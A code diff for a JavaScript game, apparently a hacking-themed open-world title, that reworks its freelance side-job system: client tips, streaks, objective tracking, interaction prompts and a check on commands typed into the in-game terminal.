     const st = flStats(); st.jobs++; st.earned += total; st.best = Math.max(st.best, FL.streak); if (!st.seen.includes(job.id)) st.seen.push(job.id);
-    store.state.notebook.push({ t: Date.now(), g: window.ZD && window.ZD.now ? window.ZD.now() : null, id: 'FL-' + job.id + '-' + st.jobs, title: 'Freelance · ' + job.track + ' · ' + FL.client.name, text: job.steps.map(s => s.ok + '. ' + s.why).join('\n\n') });
-    SFX.coin(true); store.addCredits(total, 'Freelance · paid', 'Fee ' + base + (tip ? ' + tip ' + tip : '') + (bonus ? ' + streak ' + bonus : '') + ' = ' + total + ' credits'); ui.cashPop('+' + total);
+    store.state.notebook.push({ t: Date.now(), g: window.ZD && window.ZD.now ? window.ZD.now() : null, id: 'FL-' + job.id + '-' + st.jobs, title: 'Freelance · ' + job.track + ' · ' + FL.client.name, text: job.lesson + '\n\nSteps: ' + job.objectives.map(o => o.text + ' (' + o.hint + ')').join('; ') });
+    SFX.coin(true); store.addCredits(total, 'Freelance · paid', 'Fee ' + base + (tip ? ' + tip ' + tip : FL.oos ? ' (no tip: out of scope)' : '') + (bonus ? ' + streak ' + bonus : '') + ' = ' + total + ' credits'); ui.cashPop('+' + total);
   }
-  function flStep(i, tip) {
-    const job = FL.job, w = FL.client, s = job.steps[i];
-    if (!s) { FL.streak++; flPay(tip); SFX.setVoice('ped', SFX.pedVoice(w.seed, w.female)); ui.dialogue(w.name, [job.thanks], () => flDone(), 'ped'); return; }
-    const opts = [{ label: s.ok, run() { ui.toast({ kind: 'ok', title: 'Right', text: s.why }); flStep(i + 1, tip); } }].concat(s.bad.map(b => ({ label: b[0], run() { flFail(b[1], s); } })));
-    for (let k = opts.length - 1; k > 0; k--) { const r = Math.floor(Math.random() * (k + 1)); [opts[k], opts[r]] = [opts[r], opts[k]]; }
-    ui.choice({ eyebrow: 'Freelance · ' + job.track + (job.steps.length > 1 ? ' · ' + (i + 1) + ' of ' + job.steps.length : ''), title: w.name, text: s.q, evidence: s.ev, options: opts });
-  }
-  function flFail(why, s) {
-    const w = FL.client; FL.streak = 0; if (!flStats().seen.includes(FL.job.id)) flStats().seen.push(FL.job.id);
-    ui.toast({ kind: 'warn', title: 'Not quite · no fee', text: why + ' The answer: ' + s.ok + '.' });
-    SFX.setVoice('ped', SFX.pedVoice(w.seed, w.female)); ui.dialogue(w.name, ['Hm. I will ask someone else, I think. Thanks anyway.'], () => flDone(), 'ped');
-  }
+  function flFinish() { const w = FL.client; if (!w) return; FL.streak++; flPay(); SFX.setVoice('ped', SFX.pedVoice(w.seed, w.female)); ui.dialogue(w.name, [FL.job.thanks], () => flDone(), 'ped'); }
   function flDone() { flRelease(); FL.next = 3; flCard(); }
   function flStart(w) {
-    FL.busy = true; const tip = Math.round(FL_TIP * Math.max(0, 1 - FL.wait / FL_WAIT)); w.talk = 999; w.pause = 999;
-    SFX.setVoice('ped', SFX.pedVoice(w.seed, w.female)); ui.dialogue(w.name, FL.job.ask, () => { FL.busy = false; flStep(0, tip); }, 'ped');
+    if (FL.finishing) return; w.talk = 999; w.pause = 999;
+    if (FL.tip == null) { FL.tip = Math.round(FL_TIP * Math.max(0, 1 - FL.wait / FL_WAIT)); SFX.setVoice('ped', SFX.pedVoice(w.seed, w.female)); ui.dialogue(w.name, FL.job.ask, () => { if (FL.client === w) flOpenTerminal(); }, 'ped'); return; }
+    flOpenTerminal(); // back for more: the machine is as you left it
   }
   function updateFreelance(dt, t) {
     if (!FL.on) return;
     if (!FL.client) { if (state.zone === 'out' && !state.ui) { FL.next -= dt; if (FL.next <= 0) flAssign(); } return; }
     const w = FL.client, p = chars.player.pivot.position, d = Math.hypot(w.x - p.x, w.z - p.z);
     if (w.flee > 0 && state.driving && !state.ui) { FL.streak = 0; ui.toast({ kind: 'warn', title: 'Freelance · job lost', text: 'You nearly ran over your own client. ' + w.name + ' is not waiting around for that.' }); flRelease(); FL.next = 4; flCard(); return; }
-    if (!state.ui && state.zone === 'out') FL.wait += dt;
+    if (!state.ui && state.zone === 'out' && FL.tip == null) FL.wait += dt;
     if (!w.crossing && !state.ui) { w.pause = Math.max(w.pause, 0.3); if (d < 12) w.talk = Math.max(w.talk, 0.3); } // stops on the pavement, turns to face you as you come
     if (FL.arrow) { FL.arrow.position.set(w.x, 2.7 + Math.sin(t * 3) * 0.2, w.z); FL.arrow.rotation.y = t * 2; }
     flCard(d);
@@ -3864,9 +3932,9 @@ Byte Mart gear: man <cmd> (books)  scan (Pineapple)  duck (Rubber Ducky)`;
   function flCard(d) {
     const el = $('flCard'); if (!el) return; el.hidden = !FL.on; $('flBtn').setAttribute('aria-pressed', FL.on ? 'true' : 'false'); if (!FL.on) return;
     if (d != null) { flCardT -= 1; if (flCardT > 0) return; flCardT = 6; } // the card updates every few frames, not sixty times a second
-    const tip = FL.client ? Math.round(FL_TIP * Math.max(0, 1 - FL.wait / FL_WAIT)) : 0;
-    $('flWho').textContent = FL.client ? FL.client.name + ' · ' + FL.job.track : 'Looking for the next client…';
-    $('flInfo').textContent = (FL.client && d != null ? Math.round(d) + ' m · tip ' + tip + ' cr · ' : '') + 'streak ' + FL.streak + ' · jobs ' + flStats().jobs;
+    const job = FL.job, started = FL.tip != null, tip = FL.client ? (started ? (FL.oos ? 0 : FL.tip) : Math.round(FL_TIP * Math.max(0, 1 - FL.wait / FL_WAIT))) : 0;
+    $('flWho').textContent = FL.client ? FL.client.name + ' · ' + job.track + (started ? ' · ' + FL.done.length + '/' + job.objectives.length + ' steps' : '') : 'Looking for the next client…';
+    $('flInfo').textContent = FL.client && started ? 'Back to ' + FL.client.name + ' (E) to keep working · tip ' + tip + ' cr' : (FL.client && d != null ? Math.round(d) + ' m · tip ' + tip + ' cr · ' : '') + 'streak ' + FL.streak + ' · jobs ' + flStats().jobs;
   }
 
   function faceNPC(name) { const ch = chars[name]; if (!ch) return; const p = chars.player.pivot.position; ch.yaw = Math.atan2(p.x - ch.pivot.position.x, p.z - ch.pivot.position.z); }
@@ -4012,8 +4080,9 @@ Byte Mart gear: man <cmd> (books)  scan (Pineapple)  duck (Rubber Ducky)`;
     if (state.driving) { best = leaveInter; } // E always gets you out, at any speed
     else {
       inter.forEach(o => { if (o.zone !== state.zone || (o.when && !o.when())) return; const d = Math.hypot(o.pos.x - pos.x, o.pos.z - pos.z); const dy = Math.abs(o.pos.y - pos.y); if (d < o.r && dy < 1.6 && d < bd) { bd = d; best = o; } });
+      if (!best && state.zone === 'out' && FL.on && FL.client && Math.hypot(FL.client.x - pos.x, FL.client.z - pos.z) < 2.6) { pedInter.ped = FL.client; pedInter.label = 'Help ' + FL.client.name + ' (freelance)'; best = pedInter; } // your client wins over a parked car
       if (!best && state.zone === 'out') { const c = nearestCar(pos.x, pos.z, 3.0); if (c) { carInter.car = c; carInter.label = (c.driver ? 'Jack the ' : 'Enter the ') + c.type.name.toLowerCase(); best = carInter; } }
-      if (!best && state.zone === 'out') { const fc = FL.on && FL.client && Math.hypot(FL.client.x - pos.x, FL.client.z - pos.z) < 2.6 ? FL.client : null; const w = fc || nearestPed(pos.x, pos.z, 2.3); if (w) { pedInter.ped = w; pedInter.label = w === fc ? 'Help ' + w.name + ' (freelance)' : 'Talk to ' + w.name; best = pedInter; } }
+      if (!best && state.zone === 'out') { const w = nearestPed(pos.x, pos.z, 2.3); if (w) { pedInter.ped = w; pedInter.label = 'Talk to ' + w.name; best = pedInter; } }
     }
     if (best !== current || (best && best.label !== currentLabel)) { const same = best === current; current = best; currentLabel = best ? best.label : null; ui.prompt(currentLabel); if (best && !same) SFX.tick(); }
   }
@@ -5157,6 +5226,7 @@ Byte Mart gear: man <cmd> (books)  scan (Pineapple)  duck (Rubber Ducky)`;
       const sh = ui.shell; termPrint(sh.promptText() + ' ' + line, 'cmd');
       const r = sh.run(line); if (r.clear) $('termOut').textContent = ''; else if (r.out) termPrint(r.out, r.err ? 'err' : r.ssh ? 'ok' : ''); if (r.err) SFX.buzz(); else if (r.ssh) SFX.termOn(); else SFX.enter();
       store.checkText(line + '\n' + (r.out || ''), line);
+      if (ui.termWhich === 'fl') flCheck(line, r.out);
       $('termPrompt').textContent = sh.promptText(); ui.termLogs[ui.termWhich] = $('termOut').innerHTML;
       if (r.close) ui.closeAll();
       if (r.duck) setTimeout(() => { if (state.ui === 'term' && ui.shell === sh) { ui.hist.push(r.duck); ui.histI = ui.hist.length; ui.termRun(r.duck); } }, 650); // the Rubber Ducky types the command for you, after a beat
